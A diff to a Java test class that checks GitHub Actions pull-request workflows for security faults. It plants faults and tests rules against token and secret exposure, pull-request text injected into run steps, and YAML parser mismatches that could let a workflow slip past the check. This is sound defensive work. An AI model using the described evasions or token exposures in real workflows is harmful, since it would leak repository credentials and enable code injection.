+        keeps(flow, in,PINS, "a version comment of the major version only, or of the whole version", f -> f.raw().replaceAll(l -> {
+            Matcher m = Pattern.compile("# v(\\d+)(\\.\\d+){0,2}\\b").matcher(l);
+            return !USES_LINE.matcher(l).matches() || !m.find() ? l : l.replace(m.group(), m.group(2) == null ? "# v" + m.group(1) + ".0.0" : "# v" + m.group(1));
+        }));
     }
 
-    // The rules of RULES that the file breaks, each applied as run applies it to the file; a rule that cannot read the file is broken.
-    static List<Rule> broken(Flow f) {
-        List<Rule> out = new ArrayList<>();
-        for (Rule r : RULES) {
-            boolean ok;
-            try {
-                ok = r.ok().test(f);
-            } catch (RuntimeException e) {
-                ok = false;
-            }
-            if (!ok) out.add(r);
-        }
-        return out;
-    }
-
-    // A fault and a change are judged by the whole list, as run judges the file: a rule left out of RULES catches nothing.
+    // A fault and a change are judged by the lines run reports, for the whole list: a rule left out of RULES catches nothing.
     private static void fault(Flow flow, Rule rule, String what, Consumer<Flow> plant) {
         check("pr workflow: " + what + " is caught (" + rule.name() + ")", outcome(flow, plant, rule) == Outcome.BROKEN);
     }
 
-    private static void keeps(Flow flow, Rule rule, String what, Consumer<Flow> change) {
-        check("pr workflow: " + what + " is allowed (" + rule.name() + ")", outcome(flow, change, rule) == (broken(flow).contains(rule) ? Outcome.BROKEN : Outcome.HOLDS));
+    private static void keeps(Flow flow, String in, Rule rule, String what, Consumer<Flow> change) {
+        check("pr workflow: " + what + in + " is allowed (" + rule.name() + ")", outcome(flow, change, rule) == (breaks(flow, rule) ? Outcome.BROKEN : Outcome.HOLDS));
     }
 
     private enum Outcome { HOLDS, BROKEN, NOT_MADE }
@@ -303,7 +434,7 @@ final class PrWorkflowTests {
             Flow copy = new Flow(Json.map(copy(flow.doc())), new ArrayList<>(flow.raw()));
             change.accept(copy);
             if (copy.doc().equals(flow.doc()) && copy.raw().equals(flow.raw())) return Outcome.NOT_MADE;
-            return broken(copy).contains(rule) ? Outcome.BROKEN : Outcome.HOLDS;
+            return breaks(copy, rule) ? Outcome.BROKEN : Outcome.HOLDS;
         } catch (RuntimeException e) {
             return Outcome.NOT_MADE;
         }
@@ -321,10 +452,20 @@ final class PrWorkflowTests {
         s.put("run", run.replace(from, to));
     }
 
-    // Lines put into a copy of the file after the first line that matches, as deep as the next line that is not a comment, and the copy read again.
+    // Lines put first into the steps of the tests job, in a copy of the file.
+    private static void tests(Flow f, String... lines) {
+        insert(f, jobLines(f.raw(), TESTS)[0], "\\s*steps:\\s*", lines);
+    }
+
     private static void insert(Flow f, String after, String... lines) {
+        insert(f, 0, after, lines);
+    }
+
+    // Lines put into a copy of the file after the first line from this one that matches, as deep as the next line that is not a comment, and the copy
+    // read again.
+    private static void insert(Flow f, int from, String after, String... lines) {
         List<String> raw = f.raw();
-        int at = 0;
+        int at = from;
         while (at < raw.size() && !raw.get(at).matches(after)) at++;
         int next = at + 1;
         while (next < raw.size() && (raw.get(next).isBlank() || raw.get(next).strip().startsWith("#"))) next++;
@@ -340,15 +481,68 @@ final class PrWorkflowTests {
         reread(f);
     }
 
-    // Text replaced in the first line after the first line that matches, that holds it, and the copy read again.
-    private static void edit(Flow f, String after, String from, String to) {
+    // Text replaced in the first line of the job, in the file as written, that holds it, and the copy read again.
+    private static void edit(Flow f, String job, String from, String to) {
         List<String> raw = f.raw();
-        int at = 0;
-        while (at < raw.size() && !raw.get(at).matches(after)) at++;
-        do at++; while (at < raw.size() && !raw.get(at).contains(from));
-        if (at >= raw.size()) throw new IllegalStateException("no line after " + after + " holds " + from);
+        int[] lines = jobLines(raw, job);
+        int at = lines[0];
+        while (at < lines[1] && !raw.get(at).contains(from)) at++;
+        if (at >= lines[1]) throw new IllegalStateException("no line of the job " + job + " holds " + from);
         raw.set(at, raw.get(at).replace(from, to));
         reread(f);
+    }
+
+    // The lines of a job in the file as written: from the line of its key under jobs to the next line, not blank nor a comment, as deep or less.
+    private static int[] jobLines(List<String> raw, String job) {
+        int depth = -1;
+        boolean jobs = false;
+        for (int n = 0; n < raw.size(); n++) {
+            String s = raw.get(n).strip();
+            if (s.isEmpty() || s.startsWith("#")) continue;
+            int in = indent(raw.get(n));
+            if (in == 0) {
+                jobs = s.matches("[\"']?jobs[\"']?\\s*:\\s*(#.*)?");
+                continue;
+            }
+            if (!jobs) continue;
+            if (depth < 0) depth = in;
+            if (in == depth && s.matches("[\"']?" + job + "[\"']?\\s*:\\s*(#.*)?")) {
+                int end = n + 1;
+                while (end < raw.size() && (raw.get(end).isBlank() || raw.get(end).strip().startsWith("#") || indent(raw.get(end)) > in)) end++;
+                return new int[] {n, end};
+            }
+        }
+        throw new IllegalStateException("no job " + job + " in the file");
+    }
+
+    // The runners of the report job with one more label: another runs-on, whatever it is now.
+    private static List<String> runners(Flow f, String label) {
+        Object now = job(f, REPORT).get("runs-on");
+        List<String> out = new ArrayList<>();
+        if (now instanceof List<?> l) l.forEach(x -> out.add(String.valueOf(x)));
+        else if (now instanceof String s) out.add(s);
+        out.add(label);
+        return out;
+    }
+
+    // The report job's runs-on, in the file as written, its lines and all, made a list in brackets of its runners and one more label.
+    private static void runsOn(Flow f, String label) {
+        List<String> raw = f.raw();
+        int[] lines = jobLines(raw, REPORT);
+        int at = lines[0] + 1;
+        while (at < lines[1] && !raw.get(at).matches("\\s*runs-on\\s*:.*")) at++;
+        if (at >= lines[1]) throw new IllegalStateException("the report job has no runs-on line");
+        int end = at + 1;
+        while (end < lines[1] && (raw.get(end).isBlank() || indent(raw.get(end)) > indent(raw.get(at)))) end++;
+        String list = String.join(", ", runners(f, label).stream().map(r -> "'" + r.replace("'", "''") + "'").toList());
+        String line = " ".repeat(indent(raw.get(at))) + "runs-on: [" + list + "]";
+        raw.subList(at, end).clear();
+        raw.add(at, line);
+        reread(f);
+    }
+
+    private static Map<String, Object> upload(Flow f) {
+        return step(f, TESTS, "actions/upload-artifact@");
     }
 
     private static void reread(Flow f) {
@@ -423,58 +617,99 @@ final class PrWorkflowTests {
                         + "check's reader turns \\n and \\t into characters and drops the backslash of any other, and the check does not tell such a value from "
                         + "other text of the line, also a value in single quotes or a comment: write the value in a | block, or the line without a backslash";
             }
-            if (opensQuote(line)) {
-                return at + " opens a value in quotes that does not close on that line. GitHub reads such a value on over the next lines, also a line that "
-                        + "starts with #, which the check's reader takes as a comment: keep a value in quotes on one line, or write it as a | block";
-            }
+            String node = nodeFault(line);
+            if (node != null) return at + node;
             Matcher m = BLOCK.matcher(line);
             if (m.matches()) block = m.start("key");
         }
         return null;
     }
 
-    // Whether a key or a value in quotes opens on the line and does not close on it. In single quotes '' is one '; in double quotes \ escapes.
-    static boolean opensQuote(String line) {
-        int n = line.length(), i = 0;
-        while (true) {
-            while (i < n && line.charAt(i) == ' ') i++;
-            if (i < n && line.charAt(i) == '-' && (i + 1 == n || line.charAt(i + 1) == ' ')) i++;
-            else break;
-        }
-        for (boolean key = true; i < n; key = false) {
-            while (i < n && (line.charAt(i) == '&' || line.charAt(i) == '!')) {
-                while (i < n && line.charAt(i) != ' ') i++;
-                while (i < n && line.charAt(i) == ' ') i++;
-            }
-            if (i >= n) return false;
-            char q = line.charAt(i);
-            int j = i + 1;
-            if (q != '"' && q != '\'') {
-                if (!key || q == '[' || q == '{') return false;
+    // A line outside a block read as GitHub's YAML reader reads it, from node to node: where a value or a key starts (after the indent, -, ?, a key's
+    // colon, [, { or ,), the first text that the check's reader reads otherwise, said as the rest of a sentence. Or null.
+    static String nodeFault(String line) {
+        int n = line.length(), i = 0, flow = 0;
+        boolean start = true, item = false;
+        while (i < n) {
+            char c = line.charAt(i);
+            boolean alone = i + 1 == n || line.charAt(i + 1) == ' ';
+            if (c == ' ') {
+                i++;
+            } else if (c == '#' && (i == 0 || line.charAt(i - 1) == ' ')) {
+                break;
+            } else if (start && flow == 0 && (c == '-' || c == '?') && alone) {
+                item = true;
+                i++;
+            } else if (start && (c == '&' || c == '*' || c == '!')) {
+                return " holds " + c + " where a value or a key starts: an anchor (&name), an alias (*name) or a tag (!tag or !!tag). GitHub's YAML reader "
+                        + "resolves it, so that an alias stands for the value anchored elsewhere and a key with an anchor is the key alone; the check's reader "
+                        + "takes it as text and reads a key or a value that GitHub does not. Write the value out where it is used, and put a value that starts "
+                        + "with &, * or ! in quotes, or a condition in ${{ }}";
+            } else if (start && (c == '"' || c == '\'')) {
+                int j = i + 1;
                 for (; j < n; j++) {
-                    char c = line.charAt(j);
-                    if (c == '#' && line.charAt(j - 1) == ' ') return false;
-                    if (c == ':' && (j + 1 == n || line.charAt(j + 1) == ' ')) break;
+                    char d = line.charAt(j);
+                    if (c == '"' && d == '\\') j++;
+                    else if (d == c && c == '\'' && j + 1 < n && line.charAt(j + 1) == '\'') j++;
+                    else if (d == c) break;
                 }
-                if (j >= n) return false;
+                if (j >= n) {
+                    return " opens a value in quotes that does not close on that line. GitHub reads such a value on over the next lines, also a line that "
+                            + "starts with #, which the check's reader takes as a comment: keep a value in quotes on one line, or write it as a | block";
+                }
+                int k = j + 1;
+                while (k < n && line.charAt(k) == ' ') k++;
+                boolean key = flow == 0 && k < n && line.charAt(k) == ':' && (k + 1 == n || line.charAt(k + 1) == ' ');
+                if (key && item) {
+                    return " holds a key in quotes after -. GitHub reads the item as a map of that key; the check's reader reads it as one text and "
+                            + "checks nothing of it: write the key without quotes";
+                }
+                if (key && c == '\'' && line.substring(i + 1, j).contains("''")) {
+                    return " holds a key in single quotes with '' in it, which the check's reader ends at the first quote and GitHub does not: write the "
+                            + "key without ''";
+                }
                 i = j + 1;
-                while (i < n && line.charAt(i) == ' ') i++;
-                continue;
+                start = item = false;
+            } else if ((c == '[' || c == '{') && (start || flow > 0)) {
+                flow++;
+                i++;
+            } else if (flow > 0 && (c == ']' || c == '}')) {
+                flow--;
+                start = false;
+                i++;
+            } else if (flow > 0 && c == ',' || c == ':' && (alone || flow > 0)) {
+                start = true;
+                item = false;
+                i++;
+            } else {
+                start = item = false;
+                i++;
             }
-            for (; j < n; j++) {
-                char c = line.charAt(j);
-                if (q == '"' && c == '\\') j++;
-                else if (c == q && q == '\'' && j + 1 < n && line.charAt(j + 1) == '\'') j++;
-                else if (c == q) break;
-            }
-            if (j >= n) return true;
-            int k = j + 1;
-            while (k < n && line.charAt(k) == ' ') k++;
-            if (!key || k >= n || line.charAt(k) != ':' || (k + 1 < n && line.charAt(k + 1) != ' ')) return false;
-            i = k + 1;
-            while (i < n && line.charAt(i) == ' ') i++;
         }
-        return false;
+        int kit = kitComment(line), comment = i < n ? i : -1;
+        if (kit != comment) {
+            return " holds a quote in plain text before a #. GitHub's YAML reader takes the quote as text and the # as the start of a comment; the "
+                    + "check's reader takes the quote as opening a value in quotes and reads the comment as part of the value: drop the quote, or put the "
+                    + "comment on a line of its own";
+        }
+        return null;
+    }
+
+    // Where the check's YAML reader takes a comment to start on the line, or -1: at a # at the start or after a blank, outside of the quotes that it
+    // takes every ' and " to open and close (see stripComment of sdlc.util.Yaml).
+    private static int kitComment(String line) {
+        char q = 0;
+        for (int i = 0; i < line.length(); i++) {
+            char c = line.charAt(i);
+            if (q != 0) {
+                if (c == q) q = 0;
+            } else if (c == '"' || c == '\'') {
+                q = c;
+            } else if (c == '#' && (i == 0 || line.charAt(i - 1) == ' ')) {
+                return i;
+            }
+        }
+        return -1;
     }
 
     // The file's text as written, comments too, against the kit's reading of it: each place in the text that names a secret, the whole github context,
@@ -491,20 +726,28 @@ final class PrWorkflowTests {
                 return line(text, span[0]) + " hands over the whole github context, which holds the token (as toJSON(github), github.*, github[...]), in an expression "
                         + "or in a comment: name the one property a step needs, as github.event.pull_request.number, and reword a comment";
             }
+            String event = eventRead(e);
+            Place place = event == null ? null : place(f, text, span[0]);
+            if (event != null && !envValue(place)) {
+                return line(text, span[0]) + " reads " + event + " of the event" + read(place) + ", where an expression may read of the event only "
+                        + "github.event." + String.join(", ", new java.util.TreeSet<>(EVENT_READS)) + ", by these names: give the pull request's text to a step "
+                        + "only as NAME: ${{ github.event.pull_request.body }} in the step's env, and reword a comment";
+            }
         }
         m = TOKEN.matcher(text);
         while (m.find()) {
-            String place = place(f, text, m.start());
-            if (!(FETCH_TOKEN.equals(place) && lineAt(text, m.start()).strip().equals(TOKEN_LINE))) {
+            Place place = place(f, text, m.start());
+            if (!(place != null && !place.key() && place.path().equals(FETCH_TOKEN) && lineAt(text, m.start()).strip().equals(TOKEN_LINE))) {
                 return line(text, m.start()) + " names the token (" + m.group().replaceAll("\\s+", " ") + ")" + read(place) + ": only the line " + TOKEN_LINE
                         + " in the env of the report job's first step may. Take it out, or reword the comment";
             }
         }
         m = TOKEN_NAME.matcher(text);
         while (m.find()) {
-            String place = place(f, text, m.start());
-            boolean report = place != null && place.startsWith("/jobs/" + REPORT + "/") && !place.startsWith("/jobs/" + REPORT + "/runs-on")
-                    && !place.equals("key " + FETCH_TOKEN);
+            Place place = place(f, text, m.start());
+            List<String> p = place == null ? List.of() : place.path();
+            boolean report = p.size() >= 2 && p.get(0).equals("jobs") && p.get(1).equals(REPORT) && !(p.size() >= 3 && p.get(2).equals("runs-on"))
+                    && !(place.key() && p.equals(FETCH_TOKEN));
             if (place == null || report) {
                 return line(text, m.start()) + " names " + m.group() + read(place) + ": in the report job only the line " + TOKEN_LINE + " of its first step and its "
                         + "runs-on may. Take it out, or reword the comment";
@@ -512,8 +755,8 @@ final class PrWorkflowTests {
         }
         m = PR_TEXT.matcher(text);
         while (m.find()) {
-            String place = place(f, text, m.start());
-            if (place == null || !place.matches(".*/env/[A-Za-z_][A-Za-z0-9_]*")) {
+            Place place = place(f, text, m.start());
+            if (!envValue(place)) {
                 return line(text, m.start()) + " names the pull request's text or title (" + m.group().replaceAll("\\s+", " ") + ")" + read(place) + ", not as a value "
                         + "of an env: give it to a step only as NAME: ${{ github.event.pull_request.body }} in the step's env, and reword a comment";
             }
@@ -521,13 +764,37 @@ final class PrWorkflowTests {
         return null;
     }
 
-    private static String read(String place) {
+    private static String read(Place place) {
         return place == null ? ", where the check's YAML reader reads nothing (a comment, a line it drops, or a value it reads otherwise than GitHub)"
                 : ", which the check's YAML reader reads as " + place;
     }
 
-    // Where the check's reader puts the text at this offset: the path of the value that holds it, "key " and the path of a key, or null.
-    private static String place(Flow f, String text, int at) {
+    // A value, not a key, of an env that sets a variable for steps: the env of the workflow, of a job, or of a step. An env elsewhere (under a with, of a
+    // container or a service) is not one.
+    static boolean envValue(Place place) {
+        return place != null && !place.key() && envValue(place.path());
+    }
+
+    static boolean envValue(List<String> p) {
+        int n = p.size();
+        if (n < 2 || !p.get(n - 2).equals("env") || !p.get(n - 1).matches("[A-Za-z_][A-Za-z0-9_]*")) return false;
+        return n == 2 || p.get(0).equals("jobs") && (n == 4 || n == 6 && p.get(2).equals("steps") && p.get(3).matches("\\d+"));
+    }
+
+    // The first read of the event in an expression that is not a name of EVENT_READS: an index, a wildcard, the event or the pull request whole. Or null.
+    static String eventRead(String expression) {
+        String e = LITERAL.matcher(expression).replaceAll("''");
+        Matcher m = EVENT.matcher(e);
+        while (m.find()) {
+            String names = m.group(1).replaceAll("\\s+", "").toLowerCase(java.util.Locale.ROOT);
+            boolean index = e.substring(m.end()).stripLeading().startsWith("[");
+            if (index || !EVENT_READS.contains(names.isEmpty() ? "" : names.substring(1))) return "github.event" + names + (index ? "[...]" : "");
+        }
+        return null;
+    }
+
+    // Where the check's reader puts the text at this offset: in a value or in a key, by the path to it; or null.
+    private static Place place(Flow f, String text, int at) {
         String mark = "sdlcmark";
         while (text.contains(mark)) mark += "x";
         Object doc;
@@ -536,26 +803,32 @@ final class PrWorkflowTests {
         } catch (IllegalArgumentException e) {
             return null;
         }
-        return find(doc, "", mark);
+        return find(doc, List.of(), mark);
     }
 
-    private static String find(Object node, String path, String mark) {
+    private static Place find(Object node, List<String> path, String mark) {
         if (node instanceof Map<?, ?> m) {
             for (Map.Entry<?, ?> e : m.entrySet()) {
                 String key = String.valueOf(e.getKey());
-                if (key.contains(mark)) return "key " + path + "/" + key.replace(mark, "");
-                String in = find(e.getValue(), path + "/" + key, mark);
+                if (key.contains(mark)) return new Place(with(path, key.replace(mark, "")), true);
+                Place in = find(e.getValue(), with(path, key), mark);
                 if (in != null) return in;
             }
         } else if (node instanceof List<?> l) {
             for (int i = 0; i < l.size(); i++) {
-                String in = find(l.get(i), path + "/" + i, mark);
+                Place in = find(l.get(i), with(path, String.valueOf(i)), mark);
                 if (in != null) return in;
             }
         } else if (node != null && String.valueOf(node).contains(mark)) {
-            return path;
+            return new Place(path, false);
         }
         return null;
+    }
+
+    private static List<String> with(List<String> path, String name) {
+        List<String> out = new ArrayList<>(path);
+        out.add(name);
+        return List.copyOf(out);
     }
 
     // The text of each expression as GitHub reads it, from ${{ to the first }} outside a 'string' (to the end of the text when there is none), over
@@ -595,11 +868,9 @@ final class PrWorkflowTests {
         for (Object j : jobs(f).values()) if (Json.map(j).containsKey("secrets")) return false;
         if (expressionKey(f.doc())) return false;
         boolean fetch = fetchFirst(f);
-        List<String[]> strings = new ArrayList<>();
-        strings(f.doc(), "", strings);
-        for (String[] kv : strings) {
-            for (String e : expressions(kv[0], kv[1])) {
-                if (fetch && kv[0].equals(FETCH_TOKEN) && e.strip().equals("github.token")) continue;
+        for (Str s : strings(f.doc())) {
+            for (String e : expressions(s.path(), s.value())) {
+                if (fetch && s.path().equals(FETCH_TOKEN) && e.strip().equals("github.token")) continue;
                 if (SECRETS.matcher(e).find() || TOKEN.matcher(e).find() || CONTEXT.matcher(LITERAL.matcher(e).replaceAll("''")).find()) return false;
             }
         }
@@ -638,11 +909,11 @@ final class PrWorkflowTests {
 
     // The expressions of a value: each ${{ }} in it, or the whole of an if written without one. Each is read twice: to the first }}, and as
     // GitHub reads it, to the first }} outside a 'string' (to the end of the value when there is none).
-    private static List<String> expressions(String key, String value) {
+    private static List<String> expressions(List<String> path, String value) {
         List<String> out = new ArrayList<>();
         Matcher m = EXPRESSION.matcher(value);
         while (m.find()) out.add(m.group(1));
-        if (out.isEmpty() && key.endsWith("/if")) out.add(value);
+        if (out.isEmpty() && path.get(path.size() - 1).equals("if")) out.add(value);
         for (int start = value.indexOf("${{"); start >= 0; start = value.indexOf("${{", start)) {
             int i = start + 3;
             boolean string = false;
@@ -721,12 +992,12 @@ final class PrWorkflowTests {
     }
 
     private static boolean bodyThroughEnv(Flow f) {
-        List<String[]> strings = new ArrayList<>();
-        strings(f.doc(), "", strings);
-        for (String[] kv : strings) {
-            String key = kv[0], value = kv[1];
-            if (key.endsWith("/run") && value.contains("${{")) return false;
-            if ((value.contains("pull_request.body") || value.contains("pull_request.title")) && !key.matches(".*/env/[A-Za-z_][A-Za-z0-9_]*")) return false;
+        for (Str s : strings(f.doc())) {
+            List<String> path = s.path();
+            if (path.get(path.size() - 1).equals("run") && s.value().contains("${{")) return false;
+            if (envValue(path)) continue;
+            if (PR_TEXT.matcher(s.value()).find()) return false;
+            for (String e : expressions(path, s.value())) if (eventRead(e) != null) return false;
         }
         return true;
     }
@@ -760,10 +1031,16 @@ final class PrWorkflowTests {
     }
 
     // Every string of the document with its path, list items as their index: /jobs/report/steps/3/env/SDLC_PR_BODY.
-    private static void strings(Object node, String path, List<String[]> out) {
-        if (node instanceof Map<?, ?> m) for (Map.Entry<?, ?> e : m.entrySet()) strings(e.getValue(), path + "/" + e.getKey(), out);
-        else if (node instanceof List<?> l) for (int i = 0; i < l.size(); i++) strings(l.get(i), path + "/" + i, out);
-        else if (node != null) out.add(new String[] {path, String.valueOf(node)});
+    private static List<Str> strings(Object doc) {
+        List<Str> out = new ArrayList<>();
+        strings(doc, List.of(), out);
+        return out;
+    }
+
+    private static void strings(Object node, List<String> path, List<Str> out) {
+        if (node instanceof Map<?, ?> m) for (Map.Entry<?, ?> e : m.entrySet()) strings(e.getValue(), with(path, String.valueOf(e.getKey())), out);
+        else if (node instanceof List<?> l) for (int i = 0; i < l.size(); i++) strings(l.get(i), with(path, String.valueOf(i)), out);
+        else if (node != null) out.add(new Str(path, String.valueOf(node)));
     }
 
     private static Map<String, Object> jobs(Flow f) {
